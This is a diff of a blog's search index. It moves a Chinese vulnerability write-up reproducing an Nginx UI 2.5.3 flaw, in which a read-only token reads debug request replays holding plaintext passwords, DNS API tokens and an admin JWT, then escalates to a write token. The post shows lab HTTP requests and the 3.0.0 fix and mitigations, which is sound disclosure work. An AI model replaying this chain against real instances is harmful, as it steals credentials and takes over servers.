@@ -218,14 +218,14 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞复现</tag>
-        <tag>RCE</tag>
         <tag>Adminer</tag>
         <tag>PostgreSQL</tag>
         <tag>PDO</tag>
         <tag>libpq</tag>
         <tag>OpenSSL</tag>
         <tag>NUL byte</tag>
+        <tag>RCE</tag>
+        <tag>漏洞复现</tag>
       </tags>
   </entry>
   <entry>
@@ -2807,8 +2807,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞复现</tag>
         <tag>RCE</tag>
+        <tag>漏洞复现</tag>
         <tag>CVE-2026-160222</tag>
         <tag>kotori</tag>
         <tag>InfluxDB</tag>
@@ -3572,6 +3572,76 @@
       </tags>
   </entry>
   <entry>
+    <title>Nginx UI 2.5.3 的 /api/debug 回放：只读 token 读到了密码和管理员 JWT</title>
+    <url>/2026/12/29/nginx-ui-debug-request-replay-api-read-token/</url>
+    <content><![CDATA[<h2 id="只读-token-读到的不是日志是请求本身"><a class="anchor" href="#只读-token-读到的不是日志是请求本身">#</a> 只读 token 读到的不是日志，是请求本身</h2>
+<p>Nginx UI 2.5.3 依赖的 cosy 框架带一个 debug 包， <code>router/routers.go</code>  第 91 行把它的路由挂在  <code>/api/debug</code>  下，和业务接口共用同一个带  <code>AuthRequired()</code>  的路由组。路由背后是一个内存里的请求回放：每条被审计的请求，method、URL、header、请求体、响应体、SQL 日志都在里面，最多留 100 条。</p>
+<p>2.5.3 这版开始发带 scope 的服务 token（ <code>nui_pat_</code>  前缀）。只读的  <code>api:read</code>  token 能调的接口里就有  <code>/api/debug/requests</code> 。翻出来的请求体里有新建用户时提交的明文密码、DNS 凭据里的  <code>api_token</code> ； <code>/api/login</code>  那条回放的响应体里还有完整的管理员 JWT，拿它调  <code>/api/service_tokens</code>  可以再签一个  <code>api:write</code>  token，返回 201。</p>
+<a id="more"></a>
+<h2 id="请求回放是怎么攒起来的"><a class="anchor" href="#请求回放是怎么攒起来的">#</a> 请求回放是怎么攒起来的</h2>
+<p>Nginx UI 的 HTTP 栈在  <code>router/routers.go</code>  第 89 到 91 行：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">g := root.Group(<span class="string">&quot;/&quot;</span>, middleware.AuthRequired(), middleware.Proxy())</span><br><span class="line">&#123;</span><br><span class="line">    debug.InitRouter(g)</span><br></pre></td></tr></table></figure>
+<p><code>debug</code>  是  <code>github.com/uozi-tech/cosy/debug</code> ，2.5.3 的 go.mod 里是 cosy v1.34.1。这个包的  <code>auto_init.go</code>  末尾有一个  <code>func init() &#123; AutoInit() &#125;</code> ，只要被 import，就会调  <code>InitDebugSystem</code> ，把 monitor reporter 注册到 logger 上。</p>
+<p>回放的原料来自同一套审计中间件。cosy 的  <code>logger.AuditMiddleware</code>  把  <code>c.Request.Body</code>  包成 TeeReader，读的时候顺手抄一份（上限  <code>maxAuditBodyBufferSize = 64 * 1024</code> ， <code>logger/middleware.go</code>  第 25 行）；响应侧用它自己包的  <code>responseWriter</code>  抄一份。请求结束后，这些字段连同  <code>req_header</code> 、 <code>session_logs</code> 、 <code>call_stack</code>  一起进 logMap，再由  <code>monitorReporter(requestId, logMap)</code>  送进  <code>MonitorHub</code>  的环形缓冲。 <code>debug/init.go</code>  第 33 行给的  <code>HistoryRequestLimit</code>  是 100。</p>
+<p><code>debug/router.go</code>  挂出来的路由有这些（ <code>InitRouter</code>  内部再套一层  <code>/debug</code> ，外层是  <code>/api</code> ）：</p>
+<ul>
+<li><code>GET /api/debug/requests</code> 、 <code>GET /api/debug/request/:id</code></li>
+<li><code>GET /api/debug/requests/history</code> 、 <code>GET /api/debug/requests/active</code> 、 <code>POST /api/debug/requests/search</code></li>
+<li><code>GET /api/debug/system</code> 、 <code>/heap</code> 、 <code>/goroutines</code> 、 <code>/stats</code> 、 <code>/connections</code> 、 <code>/monitor</code></li>
+<li><code>pprof.RouteRegister(g, &quot;/pprof&quot;)</code></li>
+<li><code>GET /api/debug/ws</code> 、 <code>GET /api/debug/ui/*filepath</code></li>
+</ul>
+<p>整个  <code>/debug</code>  分组还套了  <code>logger.SkipAuditMiddleware()</code> ， <code>router.go</code>  第 12 行的行内注释写的是 &quot;Skip audit logging for all debug routes&quot;。读回放这件事本身不会在审计里留下记录。</p>
+<p>2.5.3 的  <code>internal/middleware/middleware.go</code>  第 115 行是  <code>apiScopeForRequest</code> ：GET、HEAD、OPTIONS 一律按  <code>api:read</code>  校验，除非路径在  <code>serviceTokenWriteGETPaths</code>  里。那张表只有 6 条（ <code>/api/backup</code> 、 <code>/api/certs/:id/revoke</code> 、 <code>/api/domain/:name/cert</code> 、 <code>/api/geolite/download</code> 、 <code>/api/system/restart</code> 、 <code>/api/upgrade/perform</code> ），没有  <code>/api/debug</code>  的任何一条。</p>
+<p>debug 路由从 v2.2.0 起就挂在同一个路由组里，那时候只有登录用户自己的 JWT 能调；2.5.3 开始发只读 token，这条读回放的路才多了一个低权限入口。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577289340-30o2r-fig1_flow.png?v=1" alt="请求回放的来路和三条出口" /></p>
+<h2 id="本地跑一遍"><a class="anchor" href="#本地跑一遍">#</a> 本地跑一遍</h2>
+<p>用官方 v2.5.3 linux-64 release 二进制，SQLite 库，监听 127.0.0.1:19000。配置里  <code>SkipInstallation = true</code> ，先用  <code>nginx-ui reset-password</code>  重置 admin 密码。登录接口收的是  <code>encrypted_params</code> ：先  <code>POST /api/crypto/public_key</code>  拿 RSA 公钥，把  <code>&#123;&quot;name&quot;:&quot;admin&quot;,&quot;password&quot;:&quot;...&quot;&#125;</code>  用 PKCS1v15 加密再 base64，POST 到  <code>/api/login</code> ，返回的  <code>token</code>  就是管理员 JWT。</p>
+<p>登录后建一个只读 token（这一步用管理员 JWT，模拟管理员给自动化脚本发 token）：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/api/service_tokens</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer eyJhbG...s...</span><br><span class="line"></span><br><span class="line">&#123;&quot;name&quot;:&quot;art-ro&quot;,&quot;scopes&quot;:[&quot;api:read&quot;]&#125;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">201</span> Created</span><br><span class="line">&#123;&quot;id&quot;:&quot;2fmZLtOVrR3ZN_i8&quot;,&quot;name&quot;:&quot;art-ro&quot;,&quot;scopes&quot;:[&quot;api:read&quot;],&quot;creator_id&quot;:1,&quot;created_at&quot;:&quot;2026-12-30T04:28:52.115782751+08:00&quot;,&quot;token&quot;:&quot;nui_pat_2fmZLt...EIWU&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>（以上 token 值都来自本地靶场实例，下同。）</p>
+<p>换成只读 token 列回放：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/debug/requests?history=true&amp;limit=20</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer nui_pat_2fmZLt...EIWU</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;data&quot;:[&#123;&quot;request_id&quot;:&quot;3d31216c-5fe3-475a-aadb-ac01275cb0d4&quot;,&quot;correlation_id&quot;:&quot;3d31216c-5fe3-475a-aadb-ac01275cb0d4&quot;,&quot;ip&quot;:&quot;127.0.0.1&quot;,&quot;req_url&quot;:&quot;/api/service_tokens&quot;,&quot;req_method&quot;:&quot;POST&quot;,&quot;resp_status_code&quot;:&quot;201&quot;,&quot;start_time&quot;:1798576142,&quot;status&quot;:&quot;Completed&quot;,&quot;user_agent&quot;:&quot;python-requests/2.32.3&quot;,&quot;latency&quot;:&quot;7.385964ms&quot;&#125;],&quot;total&quot;:32&#125;</span><br></pre></td></tr></table></figure>
+<p>（ <code>data</code>  里是 20 条摘要，上面只留了第一条。）</p>
+<p>拿列表里的 request_id 取详情， <code>GET /api/debug/request/7cca294d-19b3-4528-90c2-18560c073d53</code>  返回的是整条 trace，对应一次新建用户的请求：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;request_id&quot;</span>: <span class="string">&quot;7cca294d-19b3-4528-90c2-18560c073d53&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_url&quot;</span>: <span class="string">&quot;/api/users&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_method&quot;</span>: <span class="string">&quot;POST&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_header&quot;</span>: <span class="string">&quot;&#123;\&quot;Accept\&quot;:[\&quot;*/*\&quot;],\&quot;Authorization\&quot;:[\&quot;[REDACTED]\&quot;],\&quot;Content-Type\&quot;:[\&quot;application/json\&quot;],\&quot;Cookie\&quot;:[\&quot;_nginx_ui_secure_session=0024ab45...\&quot;],\&quot;User-Agent\&quot;:[\&quot;python-requests/2.32.3\&quot;]&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_body&quot;</span>: <span class="string">&quot;&#123;\&quot;name\&quot;: \&quot;traceuser1\&quot;, \&quot;password\&quot;: \&quot;TrAcE#Passw0rd\&quot;&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;resp_status_code&quot;</span>: <span class="string">&quot;200&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;resp_body&quot;</span>: <span class="string">&quot;&#123;\&quot;id\&quot;:3,\&quot;created_at\&quot;:\&quot;2026-12-30T04:29:07.583098967+08:00\&quot;,\&quot;updated_at\&quot;:\&quot;2026-12-30T04:29:07.583098967+08:00\&quot;,\&quot;name\&quot;:\&quot;traceuser1\&quot;,\&quot;status\&quot;:true,\&quot;enabled_2fa\&quot;:false,\&quot;language\&quot;:\&quot;en\&quot;&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;session_logs&quot;</span>: <span class="string">&quot;[&#123;\&quot;time\&quot;:1798576147,\&quot;level\&quot;:\&quot;error\&quot;,\&quot;caller\&quot;:\&quot;github.com/uozi-tech/cosy@v1.34.1/valid/db_unique.go:44\&quot;,\&quot;message\&quot;:\&quot;[2.449ms] [rows:0] record not found SELECT id, name, name FROM `users` WHERE `name` = \\\&quot;traceuser1\\\&quot; ...\&quot;&#125;]&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>Authorization</code>  头被换成了  <code>[REDACTED]</code> ，这是 2.5.3 脱敏逻辑做的； <code>req_body</code>  里的密码没有被动过。</p>
+<p>DNS 凭据同理。往  <code>/api/dns_credentials</code>  POST 一条 Cloudflare 配置之后，对应 trace 的  <code>req_body</code>  原样留着：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;name&quot;</span>: <span class="string">&quot;repro-dns&quot;</span>, <span class="attr">&quot;provider&quot;</span>: <span class="string">&quot;Cloudflare&quot;</span>, <span class="attr">&quot;provider_code&quot;</span>: <span class="string">&quot;cloudflare&quot;</span>, <span class="attr">&quot;configuration&quot;</span>: &#123;<span class="attr">&quot;credentials&quot;</span>: &#123;<span class="attr">&quot;api_token&quot;</span>: <span class="string">&quot;CF-REP-TOKEN-9f8e7d6c5b4a&quot;</span>&#125;, <span class="attr">&quot;additional&quot;</span>: &#123;&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<h2 id="apilogin-的响应体里有管理员-jwt"><a class="anchor" href="#apilogin-的响应体里有管理员-jwt">#</a> /api/login 的响应体里有管理员 JWT</h2>
+<p>回放列表里还有一条  <code>POST /api/login</code> 。它的  <code>req_body</code>  是加密后的  <code>encrypted_params</code> ，翻不出东西；但  <code>resp_body</code>  是登录接口的完整响应：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;message&quot;</span>:<span class="string">&quot;ok&quot;</span>,<span class="attr">&quot;code&quot;</span>:<span class="number">200</span>,<span class="attr">&quot;token&quot;</span>:<span class="string">&quot;eyJhbG...WhYM&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
+<p>这是  <code>internal/user/user.go</code>  第 210 行  <code>generateJWT</code>  签出来的登录 token， <code>ExpiredTime</code>  是 24 小时（同文件第 17 行）。把它塞进 Authorization 头，就能以管理员身份调接口：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/api/service_tokens</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer eyJhbG...WhYM</span><br><span class="line"></span><br><span class="line">&#123;&quot;name&quot;:&quot;stolen-write&quot;,&quot;scopes&quot;:[&quot;api:write&quot;]&#125;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">201</span> Created</span><br><span class="line">&#123;&quot;id&quot;:&quot;JdRMOLWY4N3RqPny&quot;,&quot;name&quot;:&quot;stolen-write&quot;,&quot;scopes&quot;:[&quot;api:write&quot;],&quot;creator_id&quot;:1,&quot;created_at&quot;:&quot;2026-12-30T04:26:04.16208681+08:00&quot;,&quot;token&quot;:&quot;nui_pat_JdRMOL...WIU&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>这里不能用只读 token 直接调  <code>/api/service_tokens</code> ，它在  <code>serviceTokenInteractivePaths</code>  表里，只允许登录用户；但回放里那条 login trace 给的正是一个登录用户 token。</p>
+<p>为什么 login 没被脱敏？2.5.3 的  <code>api/audit/middleware.go</code>  第 49 到 78 行的  <code>sanitizeAuditLog</code>  只做三件事：把  <code>Authorization</code>  和  <code>X-Node-Secret</code>  两个 header 换成  <code>[REDACTED]</code> ；把 URL 里的  <code>node_secret</code>  query 换掉；handler 显式调过  <code>MarkSensitiveRequest</code>  或  <code>MarkSensitiveResponse</code>  的，把 body 换成一句占位符。整棵源码树里调过这两个函数的只有  <code>api/cluster/node.go</code> （97、148、274 行）、 <code>api/cluster/node_auth.go</code> （65 行）和  <code>mcp/service_tokens.go</code> （78、92 行），登录路径不在其中。</p>
+<p>回放是全局的： <code>MonitorHub</code>  只有一个实例，谁的请求都进同一个环形缓冲。只读 token 不需要知道管理员什么时候登录，翻一遍历史就能找到那条 login 记录。顺带一提， <code>req_header</code>  里的  <code>Cookie</code>  也没有脱敏， <code>_nginx_ui_secure_session</code>  的值原样躺在里面；这个 cookie 是短 token 接口的会话绑定，单独用处不大，但它说明白名单式的脱敏漏了哪些头。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577312453-4s6kl-fig2_chain.png?v=1" alt="从只读 token 到管理员的三段数据" /></p>
+<h2 id="300-的改法"><a class="anchor" href="#300-的改法">#</a> 3.0.0 的改法</h2>
+<p>修复在 3.0.0，两个提交都在 2026 年 11 月 5 日，对应 GHSA-r7jh-phfh-fm3q（CVE-2026-161188）。</p>
+<p><code>d29d549d04</code>  把 debug 包从 router 里摘掉， <code>router/routers.go</code>  第 122 到 125 行留了一段注释，说 cosy 的 debug monitor 故意不再 import 或挂载，因为前端从来不用它。同一次提交新增  <code>api/audit/sensitive.go</code> ，里面是一张按「方法 + gin 路由模板」索引的表，75 条（ <code>POST /api/users</code> 、 <code>POST /api/dns_credentials</code> 、 <code>POST /api/settings</code> 、证书、通知、备份、集群节点、插件设置等），每条标注脱敏 request 还是 response；表外还有按字段名判断的规则， <code>password</code> 、 <code>secret</code> 、 <code>token</code> 、 <code>apikey</code> 、 <code>privatekey</code>  这些词整词出现就换成  <code>[REDACTED]</code> 。 <code>sanitizeAuditLog</code>  改成按名字处理 header 和 query， <code>session_logs</code>  跟着一起换掉。</p>
+<p>脱敏是不是真的执行，还要看有没有人读这份审计。 <code>api/audit/middleware.go</code>  第 115 行的  <code>auditSinkConfigured</code>  判断  <code>logger.GetMonitorReporter() != nil || SLSSettings.Enable()</code> ，第 119 行的  <code>hasAuditSink</code>  用它；没有 sink 的时候，快照和脱敏一起跳过（第 207 行直接 return）。3.0.0 摘掉 debug 包之后，默认配置下 reporter 是 nil、SLS 也没开，脱敏代码在那套环境里不跑；而在 2.5.3 里，那个 reporter 正是 cosy/debug 的  <code>init()</code>  注册的，sink 本身就是那份请求回放。所以想在 3.0.0 上看到脱敏后的审计条目，得先配一个 sink（比如把 SLS 打开）。</p>
+<p>那张 75 条的路由表是人工维护的。 <code>router/audit_sensitive_routes_test.go</code>  只断言表里每一条路由都还能在注册表里找到（路由改名不会悄悄掉出脱敏），不会反过来检查所有带凭据的路由都在表里；新加的路由不在表里，就只能指望字段名规则兜底。</p>
+<p><code>e9c97f2e47</code>  补的是并发下的问题。cosy 的审计 goroutine 在 handler 返回之后才跑，这时 gin 已经把 context 交给下一个请求了；原来的 sanitizer 从活着的 context 里读路由、URL、header 和标记位，高并发时 A 请求的 body 可能套着 B 请求的规则，把本该脱敏的凭据留下来。现在 handler 结束时先拷一份快照（路由模板、URL、header、敏感标记、用户），按 request_id 交给 goroutine。</p>
+<p>在 3.0.0 上把同样的步骤走一遍， <code>/api/debug/requests</code>  直接 404：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/debug/requests?history=true&amp;limit=20</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19001</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer ***</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">404</span> Not Found</span><br><span class="line">&#123;&quot;message&quot;:&quot;not found&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>这个修复没有回补到 2.x 分支： <code>git tag --contains d29d549d04</code>  从 v3.0.0 开始。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577318207-5nx24-fig3_compare.png?v=1" alt="2.5.3 与 3.0.0 的差别" /></p>
+<h2 id="升级前先做的两件事"><a class="anchor" href="#升级前先做的两件事">#</a> 升级前先做的两件事</h2>
+<p>能升 3.0.0 就升。升不了就在反向代理层把  <code>/api/debug</code>  整个 deny 掉，并把所有  <code>api:read</code>  token 收回；这个版本里「读回放」和「看审计」是同一份权限，只读 token 的信任边界就是整个实例的凭据。</p>
+<p>升完还要轮换：只读 token 存在期间，管理员提交过的用户密码、DNS 凭据、S3 key、通知 token 都应当成已经泄露，因为那份回放不只在内存里，配了 SLS 的话，审计日志里也有一份同样的 body。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-161188</tag>
+        <tag>Nginx UI</tag>
+        <tag>cosy</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>nginx CVE-2026-141128 源码分析：TLS 1.3 keepalive 指针错位和 27 字节窗口</title>
     <url>/2026/12/22/nginx-tls13-keepalive-saved-write-handler-cve-2026-141128/</url>
     <content><![CDATA[<h2 id="问题背景与修复提交"><a class="anchor" href="#问题背景与修复提交">#</a> 问题背景与修复提交</h2>
@@ -3648,76 +3718,6 @@
         <tag>TLS 1.3</tag>
         <tag>CVE-2026-141128</tag>
         <tag>事件驱动</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Nginx UI 2.5.3 的 /api/debug 回放：只读 token 读到了密码和管理员 JWT</title>
-    <url>/2026/12/29/nginx-ui-debug-request-replay-api-read-token/</url>
-    <content><![CDATA[<h2 id="只读-token-读到的不是日志是请求本身"><a class="anchor" href="#只读-token-读到的不是日志是请求本身">#</a> 只读 token 读到的不是日志，是请求本身</h2>
-<p>Nginx UI 2.5.3 依赖的 cosy 框架带一个 debug 包， <code>router/routers.go</code>  第 91 行把它的路由挂在  <code>/api/debug</code>  下，和业务接口共用同一个带  <code>AuthRequired()</code>  的路由组。路由背后是一个内存里的请求回放：每条被审计的请求，method、URL、header、请求体、响应体、SQL 日志都在里面，最多留 100 条。</p>
-<p>2.5.3 这版开始发带 scope 的服务 token（ <code>nui_pat_</code>  前缀）。只读的  <code>api:read</code>  token 能调的接口里就有  <code>/api/debug/requests</code> 。翻出来的请求体里有新建用户时提交的明文密码、DNS 凭据里的  <code>api_token</code> ； <code>/api/login</code>  那条回放的响应体里还有完整的管理员 JWT，拿它调  <code>/api/service_tokens</code>  可以再签一个  <code>api:write</code>  token，返回 201。</p>
-<a id="more"></a>
-<h2 id="请求回放是怎么攒起来的"><a class="anchor" href="#请求回放是怎么攒起来的">#</a> 请求回放是怎么攒起来的</h2>
-<p>Nginx UI 的 HTTP 栈在  <code>router/routers.go</code>  第 89 到 91 行：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">g := root.Group(<span class="string">&quot;/&quot;</span>, middleware.AuthRequired(), middleware.Proxy())</span><br><span class="line">&#123;</span><br><span class="line">    debug.InitRouter(g)</span><br></pre></td></tr></table></figure>
-<p><code>debug</code>  是  <code>github.com/uozi-tech/cosy/debug</code> ，2.5.3 的 go.mod 里是 cosy v1.34.1。这个包的  <code>auto_init.go</code>  末尾有一个  <code>func init() &#123; AutoInit() &#125;</code> ，只要被 import，就会调  <code>InitDebugSystem</code> ，把 monitor reporter 注册到 logger 上。</p>
-<p>回放的原料来自同一套审计中间件。cosy 的  <code>logger.AuditMiddleware</code>  把  <code>c.Request.Body</code>  包成 TeeReader，读的时候顺手抄一份（上限  <code>maxAuditBodyBufferSize = 64 * 1024</code> ， <code>logger/middleware.go</code>  第 25 行）；响应侧用它自己包的  <code>responseWriter</code>  抄一份。请求结束后，这些字段连同  <code>req_header</code> 、 <code>session_logs</code> 、 <code>call_stack</code>  一起进 logMap，再由  <code>monitorReporter(requestId, logMap)</code>  送进  <code>MonitorHub</code>  的环形缓冲。 <code>debug/init.go</code>  第 33 行给的  <code>HistoryRequestLimit</code>  是 100。</p>
-<p><code>debug/router.go</code>  挂出来的路由有这些（ <code>InitRouter</code>  内部再套一层  <code>/debug</code> ，外层是  <code>/api</code> ）：</p>
-<ul>
-<li><code>GET /api/debug/requests</code> 、 <code>GET /api/debug/request/:id</code></li>
-<li><code>GET /api/debug/requests/history</code> 、 <code>GET /api/debug/requests/active</code> 、 <code>POST /api/debug/requests/search</code></li>
-<li><code>GET /api/debug/system</code> 、 <code>/heap</code> 、 <code>/goroutines</code> 、 <code>/stats</code> 、 <code>/connections</code> 、 <code>/monitor</code></li>
-<li><code>pprof.RouteRegister(g, &quot;/pprof&quot;)</code></li>
-<li><code>GET /api/debug/ws</code> 、 <code>GET /api/debug/ui/*filepath</code></li>
-</ul>
-<p>整个  <code>/debug</code>  分组还套了  <code>logger.SkipAuditMiddleware()</code> ， <code>router.go</code>  第 12 行的行内注释写的是 &quot;Skip audit logging for all debug routes&quot;。读回放这件事本身不会在审计里留下记录。</p>
-<p>2.5.3 的  <code>internal/middleware/middleware.go</code>  第 115 行是  <code>apiScopeForRequest</code> ：GET、HEAD、OPTIONS 一律按  <code>api:read</code>  校验，除非路径在  <code>serviceTokenWriteGETPaths</code>  里。那张表只有 6 条（ <code>/api/backup</code> 、 <code>/api/certs/:id/revoke</code> 、 <code>/api/domain/:name/cert</code> 、 <code>/api/geolite/download</code> 、 <code>/api/system/restart</code> 、 <code>/api/upgrade/perform</code> ），没有  <code>/api/debug</code>  的任何一条。</p>
-<p>debug 路由从 v2.2.0 起就挂在同一个路由组里，那时候只有登录用户自己的 JWT 能调；2.5.3 开始发只读 token，这条读回放的路才多了一个低权限入口。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798577289340-30o2r-fig1_flow.png?v=1" alt="请求回放的来路和三条出口" /></p>
-<h2 id="本地跑一遍"><a class="anchor" href="#本地跑一遍">#</a> 本地跑一遍</h2>
-<p>用官方 v2.5.3 linux-64 release 二进制，SQLite 库，监听 127.0.0.1:19000。配置里  <code>SkipInstallation = true</code> ，先用  <code>nginx-ui reset-password</code>  重置 admin 密码。登录接口收的是  <code>encrypted_params</code> ：先  <code>POST /api/crypto/public_key</code>  拿 RSA 公钥，把  <code>&#123;&quot;name&quot;:&quot;admin&quot;,&quot;password&quot;:&quot;...&quot;&#125;</code>  用 PKCS1v15 加密再 base64，POST 到  <code>/api/login</code> ，返回的  <code>token</code>  就是管理员 JWT。</p>
-<p>登录后建一个只读 token（这一步用管理员 JWT，模拟管理员给自动化脚本发 token）：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/api/service_tokens</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer eyJhbG...s...</span><br><span class="line"></span><br><span class="line">&#123;&quot;name&quot;:&quot;art-ro&quot;,&quot;scopes&quot;:[&quot;api:read&quot;]&#125;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">201</span> Created</span><br><span class="line">&#123;&quot;id&quot;:&quot;2fmZLtOVrR3ZN_i8&quot;,&quot;name&quot;:&quot;art-ro&quot;,&quot;scopes&quot;:[&quot;api:read&quot;],&quot;creator_id&quot;:1,&quot;created_at&quot;:&quot;2026-12-30T04:28:52.115782751+08:00&quot;,&quot;token&quot;:&quot;nui_pat_2fmZLt...EIWU&quot;&#125;</span><br></pre></td></tr></table></figure>
-<p>（以上 token 值都来自本地靶场实例，下同。）</p>
-<p>换成只读 token 列回放：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/debug/requests?history=true&amp;limit=20</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:19000</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer nui_pat_2fmZLt...EIWU</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;data&quot;:[&#123;&quot;request_id&quot;:&quot;3d31216c-5fe3-475a-aadb-ac01275cb0d4&quot;,&quot;correlation_id&quot;:&quot;3d31216c-5fe3-475a-aadb-ac01275cb0d4&quot;,&quot;ip&quot;:&quot;127.0.0.1&quot;,&quot;req_url&quot;:&quot;/api/service_tokens&quot;,&quot;req_method&quot;:&quot;POST&quot;,&quot;resp_status_code&quot;:&quot;201&quot;,&quot;start_time&quot;:1798576142,&quot;status&quot;:&quot;Completed&quot;,&quot;user_agent&quot;:&quot;python-requests/2.32.3&quot;,&quot;latency&quot;:&quot;7.385964ms&quot;&#125;],&quot;total&quot;:32&#125;</span><br></pre></td></tr></table></figure>
-<p>（ <code>data</code>  里是 20 条摘要，上面只留了第一条。）</p>
-<p>拿列表里的 request_id 取详情， <code>GET /api/debug/request/7cca294d-19b3-4528-90c2-18560c073d53</code>  返回的是整条 trace，对应一次新建用户的请求：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;request_id&quot;</span>: <span class="string">&quot;7cca294d-19b3-4528-90c2-18560c073d53&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_url&quot;</span>: <span class="string">&quot;/api/users&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_method&quot;</span>: <span class="string">&quot;POST&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_header&quot;</span>: <span class="string">&quot;&#123;\&quot;Accept\&quot;:[\&quot;*/*\&quot;],\&quot;Authorization\&quot;:[\&quot;[REDACTED]\&quot;],\&quot;Content-Type\&quot;:[\&quot;application/json\&quot;],\&quot;Cookie\&quot;:[\&quot;_nginx_ui_secure_session=0024ab45...\&quot;],\&quot;User-Agent\&quot;:[\&quot;python-requests/2.32.3\&quot;]&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;req_body&quot;</span>: <span class="string">&quot;&#123;\&quot;name\&quot;: \&quot;traceuser1\&quot;, \&quot;password\&quot;: \&quot;TrAcE#Passw0rd\&quot;&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;resp_status_code&quot;</span>: <span class="string">&quot;200&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;resp_body&quot;</span>: <span class="string">&quot;&#123;\&quot;id\&quot;:3,\&quot;created_at\&quot;:\&quot;2026-12-30T04:29:07.583098967+08:00\&quot;,\&quot;updated_at\&quot;:\&quot;2026-12-30T04:29:07.583098967+08:00\&quot;,\&quot;name\&quot;:\&quot;traceuser1\&quot;,\&quot;status\&quot;:true,\&quot;enabled_2fa\&quot;:false,\&quot;language\&quot;:\&quot;en\&quot;&#125;&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;session_logs&quot;</span>: <span class="string">&quot;[&#123;\&quot;time\&quot;:1798576147,\&quot;level\&quot;:\&quot;error\&quot;,\&quot;caller\&quot;:\&quot;github.com/uozi-tech/cosy@v1.34.1/valid/db_unique.go:44\&quot;,\&quot;message\&quot;:\&quot;[2.449ms] [rows:0] record not found SELECT id, name, name FROM `users` WHERE `name` = \\\&quot;traceuser1\\\&quot; ...\&quot;&#125;]&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>Authorization</code>  头被换成了  <code>[REDACTED]</code> ，这是 2.5.3 脱敏逻辑做的； <code>req_body</code>  里的密码没有被动过。</p>
-<p>DNS 凭据同理。往  <code>/api/dns_credentials</code>  POST 一条 Cloudflare 配置之后，对应 trace 的  <code>req_body</code>  原样留着：</p>
